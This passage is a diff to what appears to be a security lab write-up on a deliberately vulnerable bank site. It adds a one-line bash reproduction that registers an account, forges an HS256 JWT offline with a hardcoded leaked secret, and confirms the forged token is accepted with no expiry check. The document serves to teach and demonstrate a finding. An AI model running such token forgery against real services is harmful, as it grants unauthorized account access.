@@ -107,6 +107,20 @@ revoke against**. Consequences:
 pass in, standard library only, and optionally checks whether the target accepts it.
 `python3 -I scripts/jwt_forge.py --help`.
 
+### Self-contained reproduction (no stored creds)
+
+This registers a brand-new account, then forges a valid token for it **offline with
+the leaked secret — without ever calling `/login`** — and confirms the server accepts
+it. It proves the forgery needs nothing but the secret from Day 1: no password, no
+login, not even an existing account. Paste as one line:
+
+```bash
+S=00af85a8f47d41f7bfb9ce45ad1130aa; PW='Testpass123!'; U="jf_$(openssl rand -hex 3)"; R=$(curl -s -X POST https://vulnbank.org/register -H 'Content-Type: application/json' -d "{\"username\":\"$U\",\"password\":\"$PW\"}"); NEWUID=$(echo "$R"|python3 -c "import sys,json;print(json.load(sys.stdin)['debug_data']['user_id'])"); ACCT=$(echo "$R"|python3 -c "import sys,json;print(json.load(sys.stdin)['debug_data']['account_number'])"); H=$(printf '{"typ":"JWT","alg":"HS256"}'|openssl base64 -A|tr '+/' '-_'|tr -d '='); P=$(printf '{"user_id":%s,"username":"%s","is_admin":false,"iat":1765000000}' "$NEWUID" "$U"|openssl base64 -A|tr '+/' '-_'|tr -d '='); SIG=$(printf "%s.%s" "$H" "$P"|openssl dgst -sha256 -hmac "$S" -binary|openssl base64 -A|tr '+/' '-_'|tr -d '='); echo "fresh account $U (user_id $NEWUID), never logged in:"; curl -s -o /dev/null -w "  forged token -> HTTP %{http_code}\n" -H "Authorization: Bearer $H.$P.$SIG" "https://vulnbank.org/api/transactions?account_number=$ACCT"
+```
+
+`forged token -> HTTP 200` is the proof. The `iat` is set a year in the past, so a
+`200` also re-confirms there is no expiry check (Finding B) in the same run.
+
 ## 7. Lessons Learned
 
 - **HS256 + a leaked secret = game over.** The algorithm choice turns one file disclosure into a
